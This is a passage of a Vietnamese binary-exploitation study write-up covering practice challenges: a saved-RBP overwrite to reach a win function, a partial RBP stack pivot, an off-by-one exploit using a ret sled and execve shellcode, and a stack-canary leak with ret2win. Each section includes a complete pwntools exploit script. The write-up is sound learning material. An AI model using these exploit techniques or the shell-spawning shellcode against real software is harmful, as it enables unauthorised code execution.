+Ý tưởng chính của bài này sẽ là Overwrite tới <code>save_rbp</code>, chuyển hướng stack tới địa chỉ hàm <code>win</code><br>
+<img src="https://hackmd.io/_uploads/HJlzFwXVfg.png" alt="image"><br>
+Ta sẽ cần tìm 1 địa chỉ để giúp chương trình thực thi tiếp mà không bị lỗi như trên .<br>
+Lí do ghi đè rbp sẽ khiến trạng thái stack  thay đổi là do lệnh <code>leave ret</code> ở cuối (bản chất là 2 lệnh: mov rsp, rbp và pop rbp), do ta đã bof để ghi đè <code>rbp</code> nên khi nhảy lại hàm main , nó sẽ đọc giá trị mà <code>rbp</code> vừa ghi đè.<br>
+<img src="https://hackmd.io/_uploads/rycWMK7Efe.png" alt="image"><br>
+cái <code>401366</code>  kia chính là địa chỉ hàm <code>win</code> .<br>
+<img src="https://hackmd.io/_uploads/rJprGKX4Mx.png" alt="image"></p>
+<h3>script</h3>
+<div class="code-label">python</div><pre class="highlight"><code><span class="line-number">1</span><span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
+<span class="line-number">2</span>
+<span class="line-number">3</span><span class="n">context</span><span class="o">.</span><span class="n">binary</span> <span class="o">=</span> <span class="n">exe</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">&#39;./bof8&#39;</span><span class="p">,</span> <span class="n">checksec</span> <span class="o">=</span> <span class="kc">False</span><span class="p">)</span>
+<span class="line-number">4</span><span class="n">p</span> <span class="o">=</span> <span class="n">process</span><span class="p">(</span><span class="n">exe</span><span class="o">.</span><span class="n">path</span><span class="p">)</span>
+<span class="line-number">5</span>
+<span class="line-number">6</span><span class="nb">input</span><span class="p">()</span>
+<span class="line-number">7</span><span class="n">p</span><span class="o">.</span><span class="n">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;&gt; &#39;</span><span class="p">,</span> <span class="sa">b</span><span class="s1">&#39;1&#39;</span><span class="p">)</span>
+<span class="line-number">8</span>
+<span class="line-number">9</span><span class="n">payload</span>  <span class="o">=</span> <span class="sa">b</span><span class="s1">&#39;A&#39;</span> <span class="o">*</span> <span class="mi">32</span>
+<span class="line-number">10</span><span class="n">payload</span> <span class="o">+=</span> <span class="n">p64</span><span class="p">(</span><span class="mh">0x0000000000404848</span><span class="p">)</span>  
+<span class="line-number">11</span><span class="n">p</span><span class="o">.</span><span class="n">sendafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;&gt; &#39;</span><span class="p">,</span> <span class="n">payload</span><span class="p">)</span>
+<span class="line-number">12</span>
+<span class="line-number">13</span>
+<span class="line-number">14</span><span class="n">p</span><span class="o">.</span><span class="n">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;&gt; &#39;</span><span class="p">,</span> <span class="sa">b</span><span class="s1">&#39;3&#39;</span><span class="p">)</span>
+<span class="line-number">15</span><span class="n">p</span><span class="o">.</span><span class="n">interactive</span><span class="p">()</span></code></pre>
+<h1>bof9: Buffer Overflow - Stack pivot thay đổi biến</h1>
+<p><img src="https://hackmd.io/_uploads/ByYF0dVVzx.png" alt="image"><br>
+<img src="https://hackmd.io/_uploads/rJw0-tNNzl.png" alt="image"><br>
+Ta thấy ở đây có lỗi bof.<br>
+<img src="https://hackmd.io/_uploads/rJOi1tEEzg.png" alt="image"><br>
+Do có lỗi bof phía trên nên ta có thể ghi đè 2 byte của <code>saved_rbp</code>, ta sẽ lợi dụng điều này để khiển stack tới vị trí ta mong muốn.<br>
+Ta sẽ tìm địa chỉ username bằng cách đặt breakpoint tại hàm read<br>
+<img src="https://hackmd.io/_uploads/HkSRjaNEGe.png" alt="image"><br>
+Vị trí <code>rsi</code> trỏ tới chính là vị trí của username, ở đây ta chỉ có thể ghi đè được 2 byte cuối của <code>saved_rbp</code> <code>0x00007fffffffd9f0</code> là <code>d9f0</code>.<br>
+<img src="https://hackmd.io/_uploads/S1GCaaVEzl.png" alt="image"><br>
+Khi nhảy lại hàm main ta thấy <code>rbp - 0x20</code>( kích thước tối đa của biến. vậy nếu ta phải cộng thêm 20 để nó trỏ tới đúng <code>saved_rbp</code>.</p>
+<h2>Script</h2>
+<div class="code-label">python</div><pre class="highlight"><code><span class="line-number">1</span><span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
+<span class="line-number">2</span>
+<span class="line-number">3</span><span class="n">context</span><span class="o">.</span><span class="n">binary</span> <span class="o">=</span> <span class="n">exe</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">&#39;./bof9&#39;</span><span class="p">,</span> <span class="n">checksec</span> <span class="o">=</span> <span class="kc">False</span><span class="p">)</span>
+<span class="line-number">4</span>
+<span class="line-number">5</span><span class="n">p</span> <span class="o">=</span><span class="n">process</span><span class="p">(</span><span class="n">exe</span><span class="o">.</span><span class="n">path</span><span class="p">)</span>
+<span class="line-number">6</span>
+<span class="line-number">7</span><span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;user: &#39;</span><span class="p">)</span>
+<span class="line-number">8</span><span class="n">stack_leak</span> <span class="o">=</span> <span class="nb">int</span><span class="p">(</span><span class="n">p</span><span class="o">.</span><span class="n">recvline</span><span class="p">(),</span> <span class="mi">16</span><span class="p">)</span>
+<span class="line-number">9</span><span class="n">log</span><span class="o">.</span><span class="n">info</span><span class="p">(</span><span class="s2">&quot;Stack leak &quot;</span> <span class="o">+</span> <span class="nb">hex</span><span class="p">(</span><span class="n">stack_leak</span><span class="p">))</span>
+<span class="line-number">10</span>
+<span class="line-number">11</span><span class="nb">input</span><span class="p">()</span>
+<span class="line-number">12</span>
+<span class="line-number">13</span><span class="n">username_addr</span> <span class="o">=</span> <span class="n">stack_leak</span> <span class="o">-</span> <span class="mh">0x30</span>
+<span class="line-number">14</span><span class="n">fake_saved_rbp</span> <span class="o">=</span> <span class="n">username_addr</span> <span class="o">+</span> <span class="mh">0x20</span>
+<span class="line-number">15</span><span class="n">payload</span> <span class="o">=</span> <span class="n">p64</span><span class="p">(</span><span class="mh">0x13371337</span><span class="p">)</span>
+<span class="line-number">16</span><span class="n">payload</span> <span class="o">+=</span> <span class="n">p64</span><span class="p">(</span><span class="mh">0xdeadbeef</span><span class="p">)</span>
+<span class="line-number">17</span><span class="n">payload</span> <span class="o">+=</span> <span class="n">p64</span><span class="p">(</span><span class="mh">0xcafebabe</span><span class="p">)</span>
+<span class="line-number">18</span><span class="n">payload</span> <span class="o">+=</span> <span class="n">p64</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span>
+<span class="line-number">19</span><span class="c1"># payload += p64(fake_saved_rbp)[:2] # lấy từ đầu cho đến 2 byte </span>
+<span class="line-number">20</span><span class="n">payload</span> <span class="o">+=</span> <span class="n">p16</span><span class="p">(</span><span class="n">fake_saved_rbp</span> <span class="o">&amp;</span> <span class="mh">0xffff</span><span class="p">)</span>
+<span class="line-number">21</span><span class="n">p</span><span class="o">.</span><span class="n">sendafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Username: &#39;</span><span class="p">,</span> <span class="n">payload</span><span class="p">)</span>
+<span class="line-number">22</span><span class="n">p</span><span class="o">.</span><span class="n">sendafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Password: &#39;</span><span class="p">,</span> <span class="sa">b</span><span class="s1">&#39;A&#39;</span> <span class="o">*</span><span class="mi">8</span><span class="p">)</span>
+<span class="line-number">23</span>
+<span class="line-number">24</span><span class="n">p</span><span class="o">.</span><span class="n">interactive</span><span class="p">()</span></code></pre>
+<h2>bof10 : Off By One</h2>
+<p>Load vào IDA<br>
+<img src="https://hackmd.io/_uploads/SydsKzcEGx.png" alt="image"><br>
+<img src="https://hackmd.io/_uploads/HyTEiM5VGx.png" alt="image"><br>
+Ở đây ta thấy hàm main có s cho nhập 80 bytes , fgets nhập 80 bytes, <code>play_game</code>có s nhập 512 bytes, scanf nhập 512 bytes, vậy lỗi ở đâu ?<br>
+Với trường hợp ngữ cảnh bài này,fgets thì cho nhập bytes từ 0 - 79 , bytes 80 sẽ là NULL, còn scanf cho nhập 512 bytes, thêm bytes thứ 513 sẽ là NULL, ra ngoài buffer<br>
+<img src="https://hackmd.io/_uploads/HkGO6zqEMx.png" alt="image"><br>
+NX tắt =&gt; stack thực thi được<br>
+PIE tĩnh =&gt; Sử dụng đc lại gadget<br>
+ASlR bật =&gt; địa chỉ stack random<br>
+<img src="https://hackmd.io/_uploads/BybKtrcVGg.png" alt="image"><br>
+Ta thấy khi nhập đủ 512 thì byte cuối bị ghi đè <code>00</code> ( gọi là lsb) ( Phần này thuộc <code>saved_rbp</code>).<br>
+Do sự ngẫu nhiên của ASLR và khoảng dịch chuyển biến động của RBP sau khi bị sửa byte cuối, con trỏ lệnh sẽ nhảy vào các vị trí không cố định trong bộ đệm.<br>
+Để giải quyết vấn đề này, ta sẽ tạo ra một cấu trúc Payload bao gồm: [Chuỗi lệnh RET] + [Địa chỉ con trỏ Shellcode] + [Shellcode].<br>
+Cơ chế hoạt động: Hàng loạt địa chỉ của lệnh ret được chèn nối tiếp nhau (Ret Sled). Dù RIP rơi vào bất kỳ vị trí nào trong dải này, CPU sẽ tuần tự thực thi lệnh ret (bằng cách thực hiện pop liên tục trên stack) cho đến khi nạp đúng con trỏ chứa địa chỉ shellcode vào RIP<br>
+<img src="https://hackmd.io/_uploads/HJqgoY5NMe.png" alt="image"><br>
+Ta có thể dùng 1 chuỗi để đánh dấu chuỗi shellcode<br>
+<img src="https://hackmd.io/_uploads/H1HwnK94Me.png" alt="image"><br>
+Từ đó ta tìm được offset giữa <code>stack_leak</code> và shellcode là 0x88</p>
+<div class="code-label">python</div><pre class="highlight"><code><span class="line-number">1</span><span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
+<span class="line-number">2</span>
+<span class="line-number">3</span><span class="n">exe</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s2">&quot;./bof10&quot;</span><span class="p">)</span>
+<span class="line-number">4</span>
+<span class="line-number">5</span><span class="k">while</span> <span class="kc">True</span><span class="p">:</span>
+<span class="line-number">6</span>    <span class="k">try</span><span class="p">:</span>
+<span class="line-number">7</span>        <span class="n">p</span> <span class="o">=</span> <span class="n">process</span><span class="p">(</span><span class="s2">&quot;./bof10&quot;</span><span class="p">)</span>
+<span class="line-number">8</span>
+<span class="line-number">9</span>        <span class="n">p</span><span class="o">.</span><span class="n">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Your name: &#39;</span><span class="p">,</span><span class="sa">b</span><span class="s1">&#39;giangnd&#39;</span><span class="p">)</span>
+<span class="line-number">10</span>        <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;a gift for you: &#39;</span><span class="p">)</span>
+<span class="line-number">11</span>        <span class="n">stack_leak</span> <span class="o">=</span> <span class="nb">int</span><span class="p">(</span><span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;</span><span class="se">\n</span><span class="s1">&#39;</span><span class="p">,</span><span class="n">drop</span><span class="o">=</span><span class="kc">True</span><span class="p">),</span><span class="mi">16</span><span class="p">)</span>
+<span class="line-number">12</span>        <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;Stack leak: &quot;</span><span class="p">,</span><span class="nb">hex</span><span class="p">(</span><span class="n">stack_leak</span><span class="p">))</span>
+<span class="line-number">13</span>
+<span class="line-number">14</span>        <span class="n">shellcode</span> <span class="o">=</span> <span class="n">asm</span><span class="p">(</span>
+<span class="line-number">15</span><span class="w">            </span><span class="sd">&#39;&#39;&#39;</span>
+<span class="line-number">16</span><span class="sd">            mov rax, 0x3B</span>
+<span class="line-number">17</span><span class="sd">            mov rdi, 29400045130965551</span>
+<span class="line-number">18</span><span class="sd">            push rdi</span>
+<span class="line-number">19</span><span class="sd">            mov rdi, rsp</span>
+<span class="line-number">20</span><span class="sd">            xor rsi, rsi</span>
+<span class="line-number">21</span><span class="sd">            xor rdx, rdx</span>
+<span class="line-number">22</span>
+<span class="line-number">23</span><span class="sd">            syscall </span>
+<span class="line-number">24</span><span class="sd">            &#39;&#39;&#39;</span><span class="p">,</span><span class="n">arch</span> <span class="o">=</span> <span class="s1">&#39;amd64&#39;</span>
+<span class="line-number">25</span>        <span class="p">)</span>
+<span class="line-number">26</span>
+<span class="line-number">27</span>        <span class="n">ret_addr</span> <span class="o">=</span> <span class="mh">0x0000000000401357</span>
+<span class="line-number">28</span>        <span class="n">payload</span> <span class="o">=</span> <span class="n">p64</span><span class="p">(</span><span class="n">ret_addr</span><span class="p">)</span> <span class="o">*</span> <span class="mh">0x30</span>
+<span class="line-number">29</span>        <span class="n">payload</span> <span class="o">+=</span> <span class="n">p64</span><span class="p">(</span><span class="n">stack_leak</span> <span class="o">-</span> <span class="mh">0x88</span><span class="p">)</span>
+<span class="line-number">30</span>        <span class="n">payload</span> <span class="o">+=</span> <span class="n">shellcode</span>
+<span class="line-number">31</span>        <span class="n">payload</span> <span class="o">=</span> <span class="n">payload</span><span class="o">.</span><span class="n">ljust</span><span class="p">(</span><span class="mh">0x200</span><span class="p">,</span> <span class="sa">b</span><span class="s1">&#39;A&#39;</span><span class="p">)</span>
+<span class="line-number">32</span>
+<span class="line-number">33</span>        <span class="n">p</span><span class="o">.</span><span class="n">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Say something: &#39;</span><span class="p">,</span><span class="n">payload</span><span class="p">)</span>
+<span class="line-number">34</span>        <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;</span><span class="se">\n</span><span class="s1">&#39;</span><span class="p">,</span><span class="n">drop</span><span class="o">=</span><span class="kc">True</span><span class="p">)</span>
+<span class="line-number">35</span>        <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;echo hihi&#39;</span><span class="p">)</span>
+<span class="line-number">36</span>        <span class="n">resp</span> <span class="o">=</span> <span class="n">p</span><span class="o">.</span><span class="n">recvline</span><span class="p">(</span><span class="n">timeout</span><span class="o">=</span><span class="mi">1</span><span class="p">)</span>
+<span class="line-number">37</span>
+<span class="line-number">38</span>        <span class="k">if</span> <span class="sa">b</span><span class="s1">&#39;hihi&#39;</span> <span class="ow">in</span> <span class="n">resp</span><span class="p">:</span>
+<span class="line-number">39</span>            <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[+] How can someone be both handsome and lucky?&quot;</span><span class="p">)</span>
+<span class="line-number">40</span>            <span class="n">p</span><span class="o">.</span><span class="n">interactive</span><span class="p">()</span>
+<span class="line-number">41</span>    <span class="k">except</span><span class="p">:</span>
+<span class="line-number">42</span>        <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[+] I think you need luck. Try again.&quot;</span><span class="p">)</span></code></pre>
+<p>Đại khái theo mình hiểu là khi ghi đè 2 byte cuối của <code>saved_rbp</code> thành <code>00</code> thì khi hàm main kết thúc (lệnh leave; ret), thì nó sẽ nhảy vào cái cái rbp này , thì tùy vào may rủi thì nó sẽ trỏ đến shellcode được chèn vào trong stack.</p>
+<h1>Canary</h1>
+<p><img src="https://hackmd.io/_uploads/rJilk5oEfg.png" alt="image"><br>
+Thông thường, ở đầu 1 hàm, một giá trị ngẫu nhiên, gọi là canary, được tạo và được chèn vào cuối vùng rủi ro cao nơi stack có thể bị tràn. Ở cuối hàm, nó sẽ được kiểm tra xem giá trị canary này có bị sửa đổi không. Nếu có sẽ ngay lập tức exit chương trình.<br>
+Vậy thì ta hiểu rằng nếu overwrite biến cục bộ với nhau trong buffer thì không vấn đề gì. Nhưng nếu overwrite làm thay đổi giá trị canary, thì khi kiểm tra ở cuối hàm, chương trình sẽ phát hiện và kết thúc ngay lập tức.<br>
+<img src="https://hackmd.io/_uploads/rkzOE5oVGl.png" alt="image"></p>
+<h2>luyện tập</h2>
+<p><img src="https://hackmd.io/_uploads/r1BYw9jNGg.png" alt="image"><br>
+Ta có hàm read không có tự động thêm byte NULL vào cuối nên ta có thể leak được canary<br>
+<img src="https://hackmd.io/_uploads/rJZb3qs4fe.png" alt="image"><br>
+Ta có offset từ payload tới canary là <code>0x128</code> đồng thời + thêm 1 byte nữa để ghi đè byte <code>00</code> cuối canary vì có hàm read đọc đến <code>00</code> nó sẽ ngắt nên phải ghi đè để nó tiếp tục in ra cho mình.<br>
+Chương trình còn có hàm win thì ta sẽ ghi đè địa chỉ , <code>ret2win</code></p>
+<div class="code-label">python</div><pre class="highlight"><code><span class="line-number">1</span><span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
+<span class="line-number">2</span>
+<span class="line-number">3</span><span class="n">context</span><span class="o">.</span><span class="n">binary</span> <span class="o">=</span> <span class="n">exe</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">&#39;./canary&#39;</span><span class="p">,</span> <span class="n">checksec</span> <span class="o">=</span> <span class="kc">False</span><span class="p">)</span>
+<span class="line-number">4</span>
+<span class="line-number">5</span><span class="n">p</span> <span class="o">=</span> <span class="n">process</span><span class="p">(</span><span class="n">exe</span><span class="o">.</span><span class="n">path</span><span class="p">)</span>
+<span class="line-number">6</span><span class="n">payload</span> <span class="o">=</span> <span class="sa">b</span><span class="s1">&#39;A&#39;</span> <span class="o">*</span> <span class="p">(</span><span class="mi">296</span><span class="o">+</span><span class="mi">1</span><span class="p">)</span>
+<span class="line-number">7</span><span class="n">p</span><span class="o">.</span><span class="n">sendafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;name: &#39;</span><span class="p">,</span> <span class="n">payload</span><span class="p">)</span>
+<span class="line-number">8</span><span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;A&#39;</span><span class="o">*</span><span class="mi">297</span><span class="p">)</span>
+<span class="line-number">9</span><span class="n">canary</span> <span class="o">=</span> <span class="n">u64</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;</span><span class="se">\0</span><span class="s1">&#39;</span> <span class="o">+</span><span class="n">p</span><span class="o">.</span><span class="n">recv</span><span class="p">(</span><span class="mi">7</span><span class="p">))</span>
+<span class="line-number">10</span><span class="nb">print</span><span class="p">(</span><span class="s2">&quot;Canary: &quot;</span><span class="p">,</span> <span class="nb">hex</span><span class="p">(</span><span class="n">canary</span><span class="p">))</span>
+<span class="line-number">11</span>
+<span class="line-number">12</span><span class="n">payload</span> <span class="o">=</span> <span class="sa">b</span><span class="s1">&#39;A&#39;</span> <span class="o">*</span> <span class="p">(</span><span class="mi">296</span><span class="o">-</span><span class="mh">0x20</span><span class="p">)</span>
+<span class="line-number">13</span><span class="n">payload</span> <span class="o">+=</span> <span class="n">p64</span><span class="p">(</span><span class="n">canary</span><span class="p">)</span>
+<span class="line-number">14</span><span class="n">payload</span> <span class="o">+=</span> <span class="n">p64</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span>                <span class="c1"># saved_rbp</span>
+<span class="line-number">15</span><span class="n">payload</span> <span class="o">+=</span> <span class="n">p64</span><span class="p">(</span><span class="n">exe</span><span class="o">.</span><span class="n">symbols</span><span class="p">[</span><span class="s1">&#39;win&#39;</span><span class="p">]</span> <span class="o">+</span> <span class="mi">8</span><span class="p">)</span>
+<span class="line-number">16</span><span class="n">p</span><span class="o">.</span><span class="n">sendafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;feedback: &#39;</span><span class="p">,</span> <span class="n">payload</span>   <span class="p">)</span>
+<span class="line-number">17</span>
+<span class="line-number">18</span>
+<span class="line-number">19</span>
+<span class="line-number">20</span><span class="n">p</span><span class="o">.</span><span class="n">interactive</span><span class="p">()</span></code></pre>
+</body></html>
